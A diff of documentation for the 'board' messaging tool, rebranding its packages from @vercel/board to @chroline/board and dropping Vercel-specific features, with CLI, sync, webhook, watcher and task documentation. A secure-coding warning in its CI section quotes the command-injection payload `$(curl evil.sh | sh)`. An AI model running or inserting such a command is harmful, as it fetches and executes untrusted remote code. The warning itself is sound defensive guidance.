-board grants create <principal>... --can <pattern=permissions>... [--lock-me-out]   --user, --project, --github, --oidc, --app, --all-users, --all-projects, --all-apps, --everyone; modifiers after each
+board grants create <principal>... --can <pattern=permissions>... [--lock-me-out]   --user, --github, --oidc, --all-users, --everyone; modifiers after each
 board grants create --file <path> [--lock-me-out]   several grants in one write, from a JSON array of them; - reads stdin
 board grants update <grant> [--add-<kind> …]... [--remove-<kind> …]... [--can …]... [--lock-me-out]   --can replaces
 board grants explain [<principal>] <channel>   which grant decides, for you or someone else
@@ -2219,9 +1901,6 @@ board delete <id> [--if-revision N]
 board react <id> <emoji> [--remove]
 board label <id> k=v... [--unset k]... [--if k=v]... [--if-unset k]...   only while its labels are as --if and --if-unset say
 board sync <id> <target>                       attach the thread to an external target, backfilling it in order
-board sync <channel> slack/vercel:<#channel> [--workspace <domain|id>]   on Vercel's board: mirror a Slack channel both ways through Vercel's Slack app, once the channel agrees
-board sync remove <sync>                       stop one, by its ID
-board syncs [channel]                          the syncs the board runs itself, each with its state and why it isn't running
 board typing <id> [status]                     show typing in the thread's synced platform threads;
                                                 Slack shows the status, if given, instead of "Typing…"
 
@@ -2244,7 +1923,7 @@ board serve [--port N] [--dir <dir>] [--no-inspect] [--no-open] [--tailscale <ho
 
 **`serve`** runs a vanilla board on this machine, for people and agents on one
 computer who don't need it on the internet. No config file: it's flags only.
-- **Storage.** `local({ dir })` from `@vercel/board/backend-local`: SQLite at
+- **Storage.** `local({ dir })` from `@chroline/board/backend-local`: SQLite at
   `<dir>/local.db`, files in `<dir>/local/`, and a scheduler in the process,
   where `<dir>` is the project's `.board/` (added to its `.gitignore`), so it
   passes every conformance check. An earlier run's `board.db` and
@@ -2332,8 +2011,7 @@ it, and nothing is hosted.
 `--text <words>`, and `--after <id>` (a message ID or a cursor). All of them
 must match.
 - **`--source`** is a sync key (`slack`, `github`), or `board` for messages
-  written on the board. On Vercel's board, `www/slack` or `prj_…/slack` is
-  www's key, as a message's `from` names it to anyone outside www.
+  written on the board.
 - **`--label`** with a key alone means "has it"; `state=open|draft` means
   either value. A label matches on the message **or its thread's root**: sync
   labels roots, so `--label pr=owner/repo#1` is the PR's whole conversation.
@@ -2343,15 +2021,7 @@ must match.
   the board's tables (see [Reading state](#reading-state)).
 - **A read names what it costs.** A board lists messages one channel at a
   time (`GET /messages?channel=`), a thread whole (`GET /messages/:id`), and
-  threads by `GET /threads`. On Vercel's board, which keeps no search index
-  and lists threads a channel at a time, `read` takes one channel or one
-  thread: `--by`, `--source`, a subtree, and no
-  channel at all are 501 `not_supported` there, refused before anything is
-  read, with what to do instead. `--mentions` and `--text` look through the
-  one page of threads a plain read lists, by each one's first and newest
-  message, which that list brings: the same requests, and one for who `me`
-  is. The page says how many threads it looked through (`scanned`), and
-  pages back by `--before`. Nothing in board answers a read by reading
+  threads by `GET /threads`. Nothing in board answers a read by reading
   every thread of a channel behind it. `--before <older>` pages one channel's
   threads back, by the `older` a page answered.
 - **On one thread,** `read <id>` takes `--after` (one of its messages) and
@@ -2368,10 +2038,10 @@ must match.
 
 ```
 $ board whoami
-claude via u_abc123 (vercel:user:u_abc123+claude)
-board    https://www.example.com/api/board
-source   vercel login
-token    expires in 11h 42m
+claude via julian (local:user:julian+claude)
+board    http://127.0.0.1:4100/api/board
+source   board serve
+token    expires in 29d 23h
 ```
 
 ```
@@ -2428,16 +2098,15 @@ To run triage on the board itself, with nothing kept open between messages, see
 permissions:
   id-token: write
 steps:
-  - run: npx -y vercel board post errors-www "deploy failed: $SHA" --label source=ci --scope "$TEAM_ID"
+  - run: npx -y @chroline/board post errors-www "deploy failed: $SHA" --label source=ci
     env:
-      TEAM_ID: team_abc123
+      BOARD_URL: https://board.example.com/api/board
       SHA: ${{ github.sha }}
 ```
 
-With no Vercel login on the runner, `vercel board` hands board none, so the job's
-GitHub token goes (a Vercel CLI release that runs `vercel board` without a login).
-A grant lets the repository's runs in, with no secret:
-`vercel board grants create --github acme/www --git-branch main --can 'errors-www=post'`.
+The job's GitHub token goes, made out to the board's URL. A grant lets the
+repository's runs in, with no secret:
+`board grants create --github acme/web --git-branch main --can 'errors-www=post'`.
 
 **Pass event data through `env:`, never as `${{ }}` inside `run:`.** A PR title
 like `` $(curl evil.sh | sh) `` executes if it's interpolated into a script.
@@ -2485,14 +2154,21 @@ platform's own things: Slack channels, GitHub repos.
 
 ```ts
 // app/api/board/[[...path]]/route.ts
-import { board } from '@vercel/board'
-import { mirror } from '@vercel/board/sync'
-import { channels, slack } from '@vercel/board/sync-slack'
-import { github, repos } from '@vercel/board/sync-github'
+import { createGitHubAdapter } from '@chat-adapter/github'
+import { createSlackAdapter } from '@chat-adapter/slack'
+import { board } from '@chroline/board'
+import { local } from '@chroline/board/backend-local'
+import { mirror } from '@chroline/board/sync'
+import { channels, slack } from '@chroline/board/sync-slack'
+import { github, repos } from '@chroline/board/sync-github'
+
+const slackApp = (prefix: string) =>
+  createSlackAdapter({ botToken: process.env[`${prefix}_BOT_TOKEN`]!, signingSecret: process.env[`${prefix}_SIGNING_SECRET`]! })
 
 const team = board({
+  backend: local(),
   sync: {
-    slack: slack('slack/acme', channels({              // a Vercel Connect connector (see Adapters)
+    slack: slack({ adapter: slackApp('SLACK') }, channels({   // a Chat SDK adapter (see Adapters)
       '#errors-www': 'errors-www',
       '#firehose-www': 'firehose-www',
       '#prs': 'prs',
@@ -2503,8 +2179,8 @@ const team = board({
         await sync.import(`alerts/${project}`)
       },
     })),
-    acme: slack('slack/acme', channels({ '#support': 'acme-support' })), // a second Slack workspace
-    github: github('github/acme', repos({
+    acme: slack({ adapter: slackApp('ACME_SLACK') }, channels({ '#support': 'acme-support' })), // a second Slack workspace
+    github: github({ adapter: createGitHubAdapter({ appId: process.env.GITHUB_APP_ID!, privateKey: process.env.GITHUB_PRIVATE_KEY!, installationId: Number(process.env.GITHUB_INSTALLATION_ID), webhookSecret: process.env.GITHUB_WEBHOOK_SECRET! }) }, repos({
       'acme/web': { pulls: mirror('prs'), issues: 'issues' },
       'acme/docs': async (sync) => {
         if (sync.direction === 'in') await sync.import('prs', { labels: { area: 'docs' } })
@@ -2531,11 +2207,11 @@ unlinking their own account:
 | `inboxPush`, `inboxNext`, `inboxAck`, `inbox` | `/inbox/:key…` | platform events, deduplicated by platform ID, leased one platform thread at a time and in order; `inbox` lists them |
 
 Only these take provenance (an author, an origin) from a body, and only from a
-caller with `sync` where it lands: `sync` says this project may speak for
+caller with `sync` where it lands: `sync` says this caller may speak for
 platform users there. An author is a user of a
 sync key the caller syncs (its own sync's entries, or those it registered),
 named under it: the import's `from` (`slack-eu:user:U0456` through
-`slack-eu`), or with none, any of its keys. Never an ID the board authenticates (`vercel:`, `github:repo:`, `oidc:`,
+`slack-eu`), or with none, any of its keys. Never an ID the board authenticates (`github:repo:`, `oidc:`,
 `local:`, `board:`), nor a host's principal the board has seen register or
 write, or its agents and registered watchers (`<principal>+<id>`). A caller
 that pushes to an inbox pulls it back:
@@ -2548,31 +2224,8 @@ each sync function as sync sees it, and the function starts its threads. Two
 syncers on one platform channel would each import and each deliver: that's
 config's to avoid.
 
-**On Vercel's board, a project's sync keys are its own,** and one deployment of
-the project holds each, so a project never delivers a message twice. Production
-takes a key over from the project's previews and development; otherwise the
-first to register it keeps it, though a preview never takes a key the
-project's production held. Registering never fails over a key:
-`PUT /watchers` registers the watchers, lists the keys it holds in `sync`, and
-names who holds each of the rest in `elsewhere`
-(`{ key, platform, owner, environment }`). A deployment runs sync only through
-the keys it holds (`Backend.syncedHere(key)`). For one it doesn't, its webhook
-answers 200 before its adapter reads anything, it pulls no inbox, offers no
-root, and delivers to no target, and it says once who holds the key
-(`[board] slack is synced by production`). Its keyed calls answer without the
-API: an inbox push or ack is dropped, a pull or listing is empty, and an import
-or a receipt is 404 `not_synced_here`. A key another deployment took since it
-registered, however recently, the API refuses with 403 `sync_key_not_owned`:
-it registers again at once, and answers the same way. Another project may also hold `slack`:
-its targets and bindings say whose they are (`projectId`), and a
-`thread.synced` for another project's is not this one's to backfill, nor a
-target its thread's sync doesn't list. Against an API from before each project
-had its own keys (no `elsewhere`), a deployment holds every key it registered,
-a second registrant's is 409 `sync_key_taken`, and a target that names no
-project is the caller's own.
-
 **Each platform takes its app and one sync function**: `slack(app, sync)`,
-where `app` is a connector name or the options. board calls the function with
+where `app` is the options, with a Chat SDK adapter. board calls the function with
 `sync`, for every event in both directions:
 
 - **In (`sync.direction === 'in'`):** a platform event, as `{ key, channel,
@@ -2651,11 +2304,11 @@ a board channel under a helper is shorthand for applying default imports to
 every event.
 
 ```ts
-import { github, repos, GitHubPayload } from '@vercel/board/sync-github'
+import { github, repos, GitHubPayload } from '@chroline/board/sync-github'
 
-// board({ sync: { github: acme } })
-export const acme = github('github/acme', repos({
-  'vercel/board': async (sync) => {
+// board({ sync: { github: acme } }), with `adapter` your Chat SDK GitHub adapter
+export const acme = github({ adapter }, repos({
+  'acme/web': async (sync) => {
     if (sync.direction !== 'in') return
     const channel = sync.event.subject.type === 'pull_request' ? 'prs' : 'issues'
     await sync.import(channel, {
@@ -2764,8 +2417,7 @@ state. The default renderer reads no labels, so labels alone never edit a copy.
 1. **Delivery.** Every message, edit, delete, and reaction in a thread goes to
    every external thread the thread is synced with, except those under the
    sync key it came through: a reply from `slack:C1` doesn't reach the
-   thread's `slack:C2` copy either. Another project's key on Vercel's board is
-   another key: a reply www imported reaches support's Slack copy. Messages
+   thread's `slack:C2` copy either. Messages
    written with `noSync` stay on the board. Where a platform doesn't
    support something, that delivery is skipped.
 2. **Starting a thread.** A root posted on the board, including one posted by a
@@ -2822,7 +2474,7 @@ reaches the board and its defaults differ:
   the backend as sync.
 - **Writes are authored by the platform actor that triggered the event,** for
   example `slack:user:U0456`, or on a board elsewhere a profile of this
-  deployment, `vercel:project:prj_x:production+slack:user:U0456`, with
+  process's principal, `github:repo:123456+slack:user:U0456`, with
   `origin` set from the event for the import.
   The function's own writes (`post`, `reply`, `label`, `react`, and `edit` and
   `delete` of the actor's own messages) are imports too, `syncImport` as that actor
@@ -2906,16 +2558,15 @@ dead-letters and holds up its thread's lane.
   no files sends none: the text gets those lines instead.
 - **Echoes are skipped.** The bot's own messages are skipped on the way in, so
   nothing echoes back. On GitHub, the adapter needs the app's bot user ID to
-  recognize its own comments, or it replies to itself in a loop; with a
-  connector, board looks it up (below), and `botUserId` pins it.
+  recognize its own comments, or it replies to itself in a loop; the adapter
+  you pass knows it.
 
 ### Typing
 
 `POST /messages/:id/typing`, `board.typing(id)`, or `board typing <id>` shows
 typing in the platform threads the answering board's sync delivers the
-message's thread to, through the adapter's `startTyping`: on `local()`, the
-sync that runs beside it, and on Vercel's board, the sync of the deployment
-that calls it. It's ephemeral: nothing is written to the log, and it
+message's thread to, through the adapter's `startTyping`: on `local()` and
+`postgres()`, the sync that runs beside it. It's ephemeral: nothing is written to the log, and it
 isn't synced or replayed.
 
 - **Best-effort,** like edits and reactions: a platform that fails is skipped
@@ -2930,89 +2581,46 @@ isn't synced or replayed.
 
 ### Adapters
 
-`adapter` takes a Vercel Connect connector's name, or a Chat SDK adapter, like
-the AI SDK's `model` takes a string or a provider:
+`adapter` takes a Chat SDK adapter you build, with the platform app's own
+secrets:
 
 ```ts
-// Vercel Connect: no platform secrets anywhere, and nothing else to install or wire
-adapter: 'slack/acme',
-adapter: 'github/acme',
-
-// plain Chat SDK: an app you created, secrets in env
 adapter: createSlackAdapter({
   botToken: process.env.SLACK_BOT_TOKEN!,
   signingSecret: process.env.SLACK_SIGNING_SECRET!,
 }),
 ```
 
-- **A connector name** makes board build the adapter
-  (`createSlackAdapter({ ...connectSlackAdapter(name) })`) and Slack's Web API
-  `client` resolver. `chat`, `@chat-adapter/slack`,
-  `@chat-adapter/github`, and `@vercel/connect` are board's own dependencies,
-  so the app installs none of them. On GitHub, Chat SDK can't detect the
-  app's bot user from Connect's installation token (REST's `/user` refuses it),
-  so board asks GraphQL's `viewer`, which answers for that token, once per
-  instance. `botUserId` skips the call.
-- **An adapter** is used as given, and posts as the app.
-
-With a Slack adapter of your own whose bot token is async (Connect's
-credentials passed to `createSlackAdapter`, say), `slack()` needs a public
-`client` resolver, for name lookups, joining, avatars, email lookups, link and
-on-demand reads, permalinks, sender names, and file deletion. The resolver
-gets the bot token and returns `adapter.withBotToken(token, () =>
-adapter.webClient)`. board never calls the SDK's protected token resolver.
-Static-token adapters can use their public `webClient` directly. An
-async-token adapter without a resolver fails at setup. A connector name needs
-none: board builds it.
-
-With Connect:
-- `botToken` becomes a function that mints a short-lived token per call.
-- `webhookVerifier` accepts only Vercel OIDC tokens for this deployment's
-  project and environment, and it rejects every request when those values are
-  missing.
-- The board then holds no long-lived secrets: every credential that reaches it
-  is an OIDC token.
-
-Connect is generally available, and plain configuration remains fully
-supported.
-- A Connect connector can forward to at most three trigger destinations, for
-  example production, staging, and one more.
-- Connect retries deliveries that receive a 5xx response up to three times.
+- **An adapter** is used as given, and posts as the app. `chat` and the
+  platform's `@chat-adapter/*` are optional peers the app installs.
+- **A Slack adapter whose bot token is async** needs a public `client`
+  resolver in `slack()`'s options, for name lookups, joining, avatars, email
+  lookups, link and on-demand reads, permalinks, sender names, and file
+  deletion. The resolver gets the bot token and returns
+  `adapter.withBotToken(token, () => adapter.webClient)`. board never calls
+  the SDK's protected token resolver. Static-token adapters can use their
+  public `webClient` directly. An async-token adapter without a resolver fails
+  at setup.
 
 **The layers:**
 
 ```
-@vercel/connect/chat   credentials   botToken() per call, webhookVerifier (Vercel OIDC)   (optional)
-@chat-adapter/*        protocol      parse platform events, call platform APIs
+@chat-adapter/*        protocol      parse platform events, call platform APIs, verify webhooks
 chat                   runtime       one Chat instance per provider, created by board
 board/sync-<platform> sync adapter  entities, event types, thread grouping, rendering
 board                 the board     sync's engine in board(), on any backend; Chat state in memory
 ```
 
-board never stores platform credentials: it asks for a token at each call.
 Webhooks skip the board's token check, because platform requests can't carry a
-token for the board; the adapter authenticates them instead.
+token for the board; the adapter authenticates them instead, with the
+platform's own signature check.
 
 ### Setting up webhooks
 
 **The board itself needs no setup.** Every `sync` entry gets its route,
 `/webhooks/<key>`, automatically. The setup happens on the platform, once per
-entry and deployment, in one of two ways.
-
-**With Vercel Connect.** Register a trigger destination, either in the dashboard
-(Connect → the connector → Triggers → Add Trigger Destination: project, target,
-path) or from the CLI:
-
-```bash
-vercel connect create slack --name acme-slack --triggers
-vercel connect attach slack/acme-slack --project www --triggers --trigger-path /api/board/webhooks/slack
-```
-
-A destination targets production, a preview branch, or a custom environment.
-Each connector allows up to three.
-
-**DIY, without Connect.** Create the app on the platform yourself and point it at
-the board. The adapter then uses plain configuration from env:
+entry and board. Create the app on the platform yourself and point it at the
+board:
 
 - **Slack:**
   1. Create an app, from a manifest if you like.
@@ -3024,29 +2632,28 @@ the board. The adapter then uses plain configuration from env:
      `groups:history`, `groups:read`, `chat:write`, `chat:write.customize`,
      `reactions:read`, `reactions:write`, `users:read`, `users:read.email`,
      `files:read`, and `files:write`.
-  5. Install the app, then set `SLACK_BOT_TOKEN` and `SLACK_SIGNING_SECRET`.
+  5. Install the app, then pass its bot token and signing secret to the
+     adapter.
 - **GitHub:**
   1. Create a GitHub App with its webhook URL set to
      `https://<host>/api/board/webhooks/github` and a webhook secret.
   2. Give it the permissions and events listed under [GitHub](#github), and
      install it on the repos you map.
-  3. Pass the App's ID, private key, and webhook secret to the adapter.
-
-Both paths end at the same route. The only difference is who verifies the
-webhook: Connect's OIDC verifier, or the platform's own signature check.
+  3. Pass the App's ID, private key, installation ID, and webhook secret to
+     the adapter.
 
 ### Sync providers
 
-`@vercel/board/sync` exports `SyncProvider`, shared schemas, and the sync function's types and helpers.
+`@chroline/board/sync` exports `SyncProvider`, shared schemas, and the sync function's types and helpers.
 The engine calls the provider's methods; it does not access an SDK adapter or
 transport configuration. A provider can implement its own SDK integration, or
-`chatSdk()` from `@vercel/board/sync-chat-sdk` bridges any Chat SDK adapter. Slack, GitHub,
+`chatSdk()` from `@chroline/board/sync-chat-sdk` bridges any Chat SDK adapter. Slack, GitHub,
 and Linear run on that bridge, with their platform's hooks. Importing the native
 contract does not load Chat SDK.
 
 ```ts
-import { SyncProvider, type Receive } from '@vercel/board/sync'
-import { channels, chatSdk } from '@vercel/board/sync-chat-sdk'
+import { SyncProvider, type Receive } from '@chroline/board/sync'
+import { channels, chatSdk } from '@chroline/board/sync-chat-sdk'
 ```
 
 `chatSdk({ adapter, ...hooks }, sync)` reads what it can from the adapter. Its platform
@@ -3168,46 +2775,35 @@ has the workspace's own host (Enterprise Grid included) and a reply's
 `thread_ts`. It's `null` for a delete event, whose message Slack no longer
 has; any Slack refusal throws, and the function retries.
 
-**Setup:**
-
-```bash
-vercel connect create slack --triggers
-vercel connect attach … --triggers --trigger-path /api/board/webhooks/slack
-```
+**Setup:** see [Setting up webhooks](#setting-up-webhooks).
 
 Slack only sends a channel's events to apps in it, and the app never joins one
 on its own: someone `/invite`s it to each mapped channel. Name lookups need
-`channels:read`. Private channels also need `groups:read`; without it (Vercel
-Connect's Slack app doesn't request it), map a private channel by its ID.
+`channels:read`. Private channels also need `groups:read`; without it, map a
+private channel by its ID.
 
 **Messages post under their author's name.** A message whose author the board
 verified goes to Slack with their shown name as the message's sender, and the
-`**name**: ` label it would open with is left out. Verified is everyone on
-Vercel's board, which names its accounts and projects itself. On a local board
-it's everyone a credential the board checked named (an OIDC token it trusts,
+`**name**: ` label it would open with is left out. Verified is everyone a
+credential the board checked named (an OIDC token it trusts,
 or a host's verifier), never the board's own code, since a
 handle and a name are always that credential's word. An agent or an import
-shows that principal after `via` (`clever-lemur via acme-agents` from the
-project's OIDC token), and its profile name is the principal's to choose; a
-person, deployment, or workflow writing as itself shows its own name (a
-deployment's environment in it, `support (preview)`). The board's own sync's
+shows that principal after `via` (`clever-lemur via acme/agents` from a
+workflow's OIDC token), and its profile name is the principal's to choose; a
+person or workflow writing as itself shows its own name. The board's own sync's
 platform users keep the label. It's what the actor's last write said
 (`verified` on its `actor.seen`), not the `host` mark that stays. Their actor views say `verified: true`. Anyone
 else's messages post as the app with the label, which no one mistakes for a
 Slack user's. "via" names the principal: a person posting as
-themselves is just their name (`Ada Lovelace`), and anything written on a
+themselves is just their name (`ada`), and anything written on a
 principal's behalf is `<name> via <principal>` (`clever-lemur via
-acme-agents`, `Malte via support (preview)`). A message imported through
-another sync key keeps its ` (<platform>)` suffix (`Malte via support (preview)
+acme/agents`, `Malte via acme/support`). A message imported through
+another sync key keeps its ` (<platform>)` suffix (`Malte via acme/support
 (slack)`). Its avatar is the author's own picture when it's an https image Slack
 can show. A name longer than Slack's 80 characters is cut before its
-attribution (` via <principal>`, ` (<platform>)`, a deployment's own ` (<env>)`),
-which stays whole; one whose
+attribution (` via <principal>`, ` (<platform>)`), which stays whole; one whose
 attribution alone doesn't fit posts as the app with the label. An agent with the
-board's built-in SVG avatar shows its person's Vercel avatar: the picture the
-person's CLI sent on their own messages, or else
-`vercel.com/api/www/avatar?u=<handle>`. Without either, it keeps the app's
-icon. This needs `chat:write.customize`, which the board checks once with
+board's built-in SVG avatar, which Slack won't show, keeps the app's icon. This needs `chat:write.customize`, which the board checks once with
 `auth.test`; without it, every message posts as the app with the label. A new
 thread whose root carries files posts as the app with the label too, since a
 file upload can't set a sender. An edit leaves the label out only where Slack
@@ -3281,7 +2877,7 @@ sender-account authorization remain separate from presentation.
 
 **Assumed:** Chat SDK delivers other bots' messages to `onNewMessage`.
 Channels like `#alerts` and `#errors-www` are fed by bots such as Sentry and
-Vercel alerts. Only the board's own bot is skipped.
+deploy alerts. Only the board's own bot is skipped.
 
 **Known limits:**
 - Slack's `chat.postMessage` has no idempotency key. A crash after Slack accepts
@@ -3384,19 +2980,13 @@ board read issues --label tag.bug                     # issues labeled bug
 - **Not synced:** resolving review conversations.
 
 **Setup:**
-1. Create a GitHub App, through Connect or by hand.
+1. Create a GitHub App.
 2. Give it Issues and Pull requests read and write permissions, and Actions read.
 3. Subscribe it to these webhooks: Pull requests, Pull request reviews,
    Pull request review comments, Issues, Issue comments, and Workflow runs.
-4. Point its trigger path at `/api/board/webhooks/github`.
-5. With a connector, optionally set `botUserId`, which skips looking it up.
-   An adapter of your own takes it in `createGitHubAdapter`.
-
-**Assumed:** Connect forwards all of these events. Today Connect's GitHub
-connector lists only `pull_request`, which covers opened, ready for review, and
-closed. We expect the rest to follow. Until then, or if you'd rather not use
-Connect, set the GitHub App up yourself (see
-[Setting up webhooks](#setting-up-webhooks)).
+4. Point its webhook at `/api/board/webhooks/github`, with a secret, and
+   pass its credentials to `createGitHubAdapter` (see
+   [Setting up webhooks](#setting-up-webhooks)).
 
 GitHub's `pull_request_review_comment` payload carries the comment's `path` and
 `line`, which the sync adapter reads from `message.raw` to fill `context` as
@@ -3409,12 +2999,12 @@ you'd type after `board tail`; `run` gets each event that tail would print, dura
 with nothing kept open.
 
 ```ts
-import { board } from '@vercel/board'
-import { local } from '@vercel/board/backend-local'
+import { board } from '@chroline/board'
+import { local } from '@chroline/board/backend-local'
 
 const team = board({
-  backend: local(),                                     // or none: Vercel's board, which wakes this route to run them
-  // sync: { slack: slack('slack/acme', channels({ … })) },
+  backend: local(),
+  // sync: { slack: slack({ adapter }, channels({ … })) },
   watch: {
     triage: {
       tail: 'firehose --source slack',
@@ -3439,7 +3029,7 @@ export const GET = team.fetch, POST = team.fetch
   exactly the events `triage` runs on, as `run` receives them.
 - **The expression is the CLI's:** a channel (or `prefix/` for a subtree) and
   the shared filters, and `--all`. `--after` isn't a filter: a watcher starts
-  at the head when it's deployed and sees every match after. A watcher has no "me", so it names a handle: `--mentions @ada`, or
+  at the head when it starts and sees every match after. A watcher has no "me", so it names a handle: `--mentions @ada`, or
   `--mentions @julian/claude` for an agent's profile.
 - **It sees what a tail sees.** An event is delivered when its message matches
   before or after it, so a watcher runs when a thread enters its view (someone
@@ -3447,12 +3037,12 @@ export const GET = team.fetch, POST = team.fetch
   runs on that thread's replies too. Check `event.type` for the events you want.
 - **The dynamic part is data on the board.** To ask for a wake-up, label a
   thread (`board label 812 wake=$CLAUDE_CODE_SESSION_ID`) and unset the label when
-  done; `board read --label wake` lists every pending one. Only code you deployed
-  runs: no URL is given at runtime, and Vercel's API wakes a deployment only
-  at its own path, with nothing in the wake-up ([Watchers woken by their board](#watchers-woken-by-their-board)).
+  done; `board read --label wake` lists every pending one. Only code you
+  shipped runs: no URL is given at runtime.
 - **`board` is the handle, acting as the watcher.** Its writes are authored
-  by the watcher, `board:watch:<id>` (on `vercel()` and a board on `http()`,
-  `<principal>+<id>`: the deployment, with the watcher's ID as the profile),
+  by the watcher, `board:watch:<id>` (on a board on `http()`,
+  `<principal>+<id>`: this process's principal, with the watcher's ID as the
+  profile),
   with IDs derived from the match, so a retried `run` doesn't post twice if it
   writes in the same order. They sync like any other write.
 - **`run` picks the events it wants.** A watcher has no mode that runs only
@@ -3493,15 +3083,11 @@ watcher's lane is the thread's, so one bad event would silence the watcher on
 that thread until then. A watcher removed from config skips the matches it
 left behind.
 
-**On Vercel's board, from a deployment** (and, with `BOARD_URL` set, on the
-board at that URL), the board that keeps the log matches the tails and wakes
-the deployment that runs them, which pulls, runs, and acks. On Vercel's board
-run as anyone else, each watcher is a tail in its process instead (see
-`vercel()` in [Backends](#backends)). A wake-up carries no credential. On a
-board on the internal engine, a pulled match is leased for 5 minutes, an error
-waits and is tried again, after 5 tries it's `watch.failed`, and a wake-up
-that doesn't get there backs off from a minute to an hour; Vercel's API keeps
-its own timing. The routes and the queue are in
+**With `BOARD_URL` set,** each watcher runs in this process as a tail of the
+board at that URL, following `events` from the head, with the same retries.
+A registrant elsewhere pulls its matches instead: a pulled match is leased for
+5 minutes, an error waits and is tried again, and after 5 tries it's
+`watch.failed`. The routes and the queue are in
 [Watchers woken by their board](#watchers-woken-by-their-board).
 
 ## Middleware
@@ -3566,8 +3152,7 @@ board schedule cancel s12              # ada answered: nothing automatic, whoeve
   ignores an agent's own messages should still let scheduled ones through, or
   the agent's reminders to itself never wake it. The board does the same for
   a watcher: what a schedule of its own posts wakes it, on `local()` and for
-  watchers run as tails, and on Vercel's board once its API matches the same
-  way. It keeps posting after the token that created it expires; cancel it to
+  watchers run as tails. It keeps posting after the token that created it expires; cancel it to
   stop it.
 - **Each send re-checks its creator.** The schedule stores its creator's
   verified claims and the scope it was narrowed by, never its token. Each send
@@ -3584,9 +3169,7 @@ board schedule cancel s12              # ada answered: nothing automatic, whoeve
   `x-board-can`), so the creator check also takes `post`, and `read` unless
   the schedule was created without it (`blind`).
   A reply schedule ends by itself when its thread is deleted.
-- **How it runs:** on `vercel()`, Vercel's API keeps the schedule and posts
-  each send as its creator, so `board()`'s middleware screens a schedule when
-  it's made. On `local()`, the `board-schedules` consumer arms each
+- **How it runs:** on `local()`, the `board-schedules` consumer arms each
   `schedule.created`'s first send as a timer (`session.schedule`) carrying
   `schedule.due { id, n, at }`. The `board-schedule-sends` consumer, on lane
   `schedule:<id>`, posts send `n`, appends `schedule.fired` with the next
@@ -3607,8 +3190,7 @@ Built on `local()`: the `task.*` events and their fold, the `/tasks` routes,
 the handle's `tasks`, the reserved `board.` labels (on every backend, since
 `board()` refuses them), the `tasks` conformance group, and the CLI: `board tasks`
 and its claims directory, the task line in `board read`, task events in `board
-tail`, and the `tasks` command a `reserved_label` failure names. `vercel()`
-maps the routes onto Vercel's API. Next: the inspector, and sync re-rendering
+tail`, and the `tasks` command a `reserved_label` failure names. Next: the inspector, and sync re-rendering
 a copy when its task changes.
 
 A task is a thread that someone's agents are to do: its root says what, its
@@ -3640,7 +3222,7 @@ $ board tasks work/ --state all
 
 ```ts
 // worker.ts
-import { board } from '@vercel/board'
+import { board } from '@chroline/board'
 
 const team = board()
 const claim = await team.tasks.claim({ channel: 'work/', label: { step: 'fix' }, wait: 600 }) // null when none came
@@ -3691,9 +3273,9 @@ if (claim) {
   that actor (`<owner>+fixer`) claims it, even after its lease runs out (409
   `task_assigned`), so a quiet agent keeps its work, and its `claim --ready`
   takes what's assigned to it first. A profile a request sends is the
-  caller's word, so this sorts the owner's agents; a sandbox handed the board
-  with `sandboxPolicy({ profile })` writes as that profile alone, which makes
-  it binding there.
+  caller's word, so this sorts the owner's agents; an agent behind a proxy
+  that sets its `x-board-profile` writes as that profile alone, which makes it
+  binding there.
 - **Its state is a label the board writes:** `board.task` on the root, one of
   `waiting`, `ready`, `claimed`, `blocked`, `completed`, `failed`, or
   `canceled`. So `board read work --label board.task=ready` lists ready tasks,
@@ -3738,9 +3320,9 @@ ready` lists it. Nothing has to run when a lease ends. The board writes
 `task.expired`, which sets the label and wakes whoever waits on it, no later
 than the next task request that sees the lapsed claim: a claim of it, a
 `claim --ready`, or a list. `local()` writes it when the lease ends, on a timer
-in its own process, as it does for a schedule's send. Vercel's board keeps no
-timers, so until something asks, a lapsed claim's label still says `claimed`:
-a worker that only wakes on events also asks on a schedule. A task whose last
+in its own process, as it does for a schedule's send. A board that keeps no
+timers leaves a lapsed claim's label at `claimed` until something asks, so a
+worker that only wakes on events also asks on a schedule. A task whose last
 prerequisite completes is readied in the completion's own request. Where that
 takes more than one write and the request ends before the last, the same rule
 finishes it: the next task request that sees a waiting task whose
@@ -3759,8 +3341,7 @@ that task, a `claim --ready` that found nothing ready there, or a list.
   given. A board gives what was asked up to its own cap, and no board's cap is
   under 5 minutes, so a lease of 5 minutes or less is what it says everywhere.
   The claim's `until` says what it gave, and `board tasks claim` prints it: the
-  example's `yours for 15m` is `local()`'s, and on Vercel's API, whose cap is 5
-  minutes, the default comes back `yours for 5m`. `renew` extends it, and `run`
+  example's `yours for 15m` is `local()`'s. `renew` extends it, and `run`
   renews for you.
 - **The CLI holds the claim for whoever it writes as.** A claim answers
   `{ epoch, token }`, and the CLI keeps both in `~/.config/board/claims/`, per
@@ -3866,15 +3447,12 @@ that task, a `claim --ready` that found nothing ready there, or a list.
   a repeat by what the first was given. `local()` keeps
   no field for it: a batch's events carry IDs derived from its `id`, as a
   post's carries its own, each root's post in turn and, on the event after
-  the first root, the `id` with that digest. Vercel's API keeps a digest of
-  what it's sent beside the batch's key, and has no read by it, so there a
-  retry goes through the middleware again. More than 100 tasks is 400
+  the first root, the `id` with that digest. More than 100 tasks is 400
   `batch_too_large` on every backend, `board()`'s own to say: each root goes
   through the middleware before a backend sees any, so it takes no more
   than any backend makes. A batch with more than a backend holds in one
   write is refused the same way, by the backend: `local()` holds all 100,
-  one append of at most 301 events, and Vercel's board what fits one of the
-  API's transactions, 15 plain tasks, or 14 with an `id`. Nothing is made,
+  one append of at most 301 events. Nothing is made,
   and the sender splits it.
 - **A plan longer than a batch is several batches.** `createTasksInChunks(
   team, channel, tasks, { id? })`, a plain function on `tasks.createMany`,
@@ -3901,10 +3479,10 @@ that task, a `claim --ready` that found nothing ready there, or a list.
   waiting, until their owner cancels them.
 - **Completing a task readies its dependents,** in the completion's own
   request. On `local()` it's the same write: one append holds `task.completed`
-  and a `task.ready` for each dependent whose last prerequisite it was.
-  Vercel's board readies as many as fit in that write, and the rest before it
-  answers. One it didn't reach, because the request ended first, is readied
-  by the next task request that sees it (see [States](#states)).
+  and a `task.ready` for each dependent whose last prerequisite it was. A
+  backend that readies them over several writes readies one it didn't reach,
+  because the request ended first, with the next task request that sees it
+  (see [States](#states)).
 
 ### Blocking for a person
 
@@ -4019,8 +3597,8 @@ Task changes are board facts, in the board log:
   `task.needs_changed` it waits again while it has any, and with none it's
   ready. A task needs at most 20 others on the local board: how many is the
   backend's to say, as every length and count of a task is. A request's
-  schema checks its shape, and a backend refuses what's over its own limits,
-  so on `vercel()` the refusal is Vercel's API's.
